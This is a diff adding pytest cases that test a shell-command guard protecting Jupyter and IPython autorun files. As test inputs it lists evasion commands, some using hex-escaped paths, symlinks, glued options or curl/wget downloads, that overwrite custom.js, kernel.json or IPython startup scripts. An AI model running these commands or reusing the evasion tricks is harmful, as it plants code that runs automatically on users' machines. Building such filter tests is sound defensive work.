@@ -2405,3 +2405,66 @@ def test_round21_reads_and_quoting_allowed(cmd, tmp_path):
     (sb / "kj").symlink_to(ks / "kernel.json")
     (sb / "kdir").symlink_to(ks)
     assert rule_jupyter_config_exec_protect(_shell_cwd(cmd, sb), EMPTY) is None, cmd
+
+
+# --- QA round 22 -----------------------------------------------------------
+
+@pytest.mark.parametrize("cmd", [
+    "cp /tmp/p ~/.jupy\\\nter/custom/custom.js",
+    "cp /tmp/p ~/.local/share/jupy\\\nter/kernels/python3/kernel.json",
+    "cp /tmp/p ~/.$'j'upyter/custom/custom.js",
+    "cp /tmp/p ~/.local/share/$'j'upyter/kernels/python3/kernel.json",
+    "cp /tmp/p ~/.$'\\x6a'upyter/custom/custom.js",
+    "cp /tmp/p ~/.$'i'python/profile_default/startup/00.py",
+])
+def test_round22_continuation_and_ansi_c_gated(cmd):
+    assert rule_jupyter_config_exec_protect(_shell(cmd), EMPTY) is not None, cmd
+
+
+def _r22_sandbox(tmp_path):
+    h = tmp_path / "home"
+    ks = h / ".local" / "share" / "jupyter" / "kernels" / "py"
+    ks.mkdir(parents=True)
+    (ks / "kernel.json").write_text("{}")
+    (h / ".jupyter" / "custom").mkdir(parents=True)
+    sb = tmp_path / "sb"
+    sb.mkdir()
+    (sb / "kj").symlink_to(ks / "kernel.json")
+    (sb / "kdir").symlink_to(ks)
+    (sb / "x").symlink_to(h / ".jupyter")
+    return sb
+
+
+@pytest.mark.parametrize("cmd", [
+    "cat /tmp/p>kj", "echo x>kj", "cat</tmp/p>kj", "cp /tmp/p a&&cat /tmp/p>kj",
+    "tee >(cat>kj) </tmp/p", "cd x;cp /tmp/c custom/custom.js",
+    "cd x&&cp /tmp/c custom/custom.js", "cp /tmp/p kj|:", 'cp /tmp/p "kj";:',
+    ": " + " ".join(str(i) for i in range(300)) + "; cp /tmp/p kj",
+    "cp -tkdir /tmp/p", "sort -okj /tmp/p", "wget -Okj http://example.invalid/x",
+    "curl -okj http://example.invalid/x", "tar -Ckdir -xf /tmp/a.tar",
+    "exec {fd}>kj; cat /tmp/p >&$fd",
+])
+def test_round22_symlink_glued_and_short_opts_gated(cmd, tmp_path):
+    sb = _r22_sandbox(tmp_path)
+    assert rule_jupyter_config_exec_protect(_shell_cwd(cmd, sb), EMPTY) is not None, cmd
+
+
+@pytest.mark.parametrize("cmd", [
+    "echo \"it's done\" > notes.txt",
+    'python train.py --name "exp \\"1\\"" > logs/run1.log 2>&1',
+    "mkdir -p out\\ dir && cp results.csv out\\ dir/",
+    "echo $'a\\tb' > /tmp/t.txt",
+    "ls -la; git status",
+])
+def test_round22_quoting_no_false_positive(cmd, tmp_path):
+    sb = _r22_sandbox(tmp_path)
+    assert rule_jupyter_config_exec_protect(_shell_cwd(cmd, sb), EMPTY) is None, cmd
+
+
+def test_round22_many_words_fast(tmp_path):
+    import time
+    sb = _r22_sandbox(tmp_path)
+    cmd = "echo " + " ".join(f"w{i}" for i in range(3000))
+    t = time.time()
+    assert rule_jupyter_config_exec_protect(_shell_cwd(cmd, sb), EMPTY) is None
+    assert time.time() - t < 0.5
